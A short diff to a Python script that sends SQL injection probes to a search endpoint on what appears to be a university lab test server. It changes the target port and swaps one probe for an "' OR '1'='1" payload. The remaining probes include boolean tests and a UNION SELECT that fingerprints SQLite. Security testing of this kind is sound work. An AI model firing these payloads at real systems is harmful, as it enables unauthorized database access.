@@ -2,12 +2,12 @@
 import urllib.parse
 import urllib.request
 
-BASE = "http://cns-test.idlab.uantwerpen.be:50010/search?q="
+BASE = "http://cns-test.idlab.uantwerpen.be:50013/search?q="
 
 PROBES = [
     ("baseline", "test"),
     ("single_quote", "'"),
-    ("bool_true_dash", "' AND 1=1--"),
+    ("bool_true_dash", " q=' OR '1'='1"),
     ("bool_false_dash", "' AND 1=2--"),
     ("bool_true_hash", "' AND 1=1#"),
     ("sqlite_version_1col", "' UNION SELECT sqlite_version()--"),
